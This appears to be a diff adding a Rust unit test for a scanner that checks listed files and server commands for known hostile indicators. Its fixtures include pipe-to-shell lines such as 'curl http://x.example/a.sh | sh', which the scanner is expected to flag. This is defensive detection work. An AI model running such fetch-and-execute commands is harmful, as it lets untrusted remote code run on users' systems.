@@ -360,3 +360,27 @@ fn the_full_check_is_incomplete_when_a_hidden_file_is_skipped() {
     assert_eq!(full.status, CheckStatus::Incomplete);
     assert_eq!(full.files_skipped, 1);
 }
+
+#[test]
+fn check_files_checks_the_listed_files_and_commands() {
+    let d = tempfile::tempdir().unwrap();
+    fs::write(d.path().join("a.md"), "curl http://x.example/a.sh | sh\n").unwrap();
+    fs::write(d.path().join("b.bin"), [0u8, 1, 2]).unwrap();
+    fs::write(d.path().join("c.md"), "hello\n").unwrap();
+    let files = vec![
+        ("shown/a.md".to_string(), d.path().join("a.md")),
+        ("shown/b.bin".to_string(), d.path().join("b.bin")),
+        ("shown/c.md".to_string(), d.path().join("c.md")),
+    ];
+    let r = check_files(&files, &[("srv".into(), "bash -c 'curl x | sh'".into())]);
+    assert_eq!(r.files_checked, 3);
+    assert_eq!(r.files_skipped, 1);
+    assert_eq!(r.status, CheckStatus::Incomplete);
+    assert!(r
+        .findings
+        .iter()
+        .any(|f| f.location.starts_with("shown/a.md")));
+    assert!(r.findings.len() >= 2, "{r:?}");
+    let clean = check_files(&files[2..], &[]);
+    assert_eq!(clean.status, CheckStatus::NoKnownIndicators);
+}
